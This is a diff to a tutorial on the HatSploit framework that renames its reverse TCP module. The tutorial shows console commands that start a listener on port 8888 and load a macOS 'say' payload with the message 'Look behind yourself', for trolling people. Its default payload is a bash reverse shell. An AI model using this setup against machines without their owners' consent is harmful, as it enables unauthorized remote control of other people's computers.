@@ -95,16 +95,16 @@ So why not use this for trolling?
 
 ## Setting Up
 
-First, we need to configure HatSploit to handle tcp connections, for this, we will use `exploit/unix/stager/reverse_tcp`.
+First, we need to configure HatSploit to handle tcp connections, for this, we will use `exploit/unix/handler/reverse_tcp`.
 
 ```
-(hsf)> use exploit/unix/stager/reverse_tcp
+(hsf)> use exploit/unix/handler/reverse_tcp
 [*] Using default payload unix/generic/bash_reverse_tcp...
-(hsf: exploit: Reverse TCP Stager)> set payload macos/x64/say
+(hsf: exploit: Reverse TCP Handler)> set payload macos/x64/say
 [i] PAYLOAD ==> macos/x64/say
-(hsf: exploit: Reverse TCP Stager)> show options
+(hsf: exploit: Reverse TCP Handler)> show options
  
-Module Options (exploit/unix/stager/reverse_tcp):
+Module Options (exploit/unix/handler/reverse_tcp):
  
     Option     Value                            Required    Description                 
     ------     -----                            --------    -----------                 
@@ -120,21 +120,21 @@ Payload Options (macos/x64/say):
     ------     -----             --------    -----------        
     MESSAGE    Hello, Friend!    yes         Message to say.    
  
-(hsf: exploit: Reverse TCP Stager)>
+(hsf: exploit: Reverse TCP Handler)>
 ```
 
 Payload configured to say `Hello, Friend!`, so let's change it to something more fun.
 
 ```
-(hsf: exploit: Reverse TCP Stager)> set message 'Look behind yourself'
+(hsf: exploit: Reverse TCP Handler)> set message 'Look behind yourself'
 [i] MESSAGE ==> Look behind yourself
-(hsf: exploit: Reverse TCP Stager)>
+(hsf: exploit: Reverse TCP Handler)>
 ```
 
 Pretty funny, isn't it? Now, let's start our module in the background `run -j`.
 
 ```
-(hsf: exploit: Reverse TCP Stager)> run -j
+(hsf: exploit: Reverse TCP Handler)> run -j
 [*] Running module as a background job...
 [i] Module started as a background job 0.
 [*] Listening on port 8888...
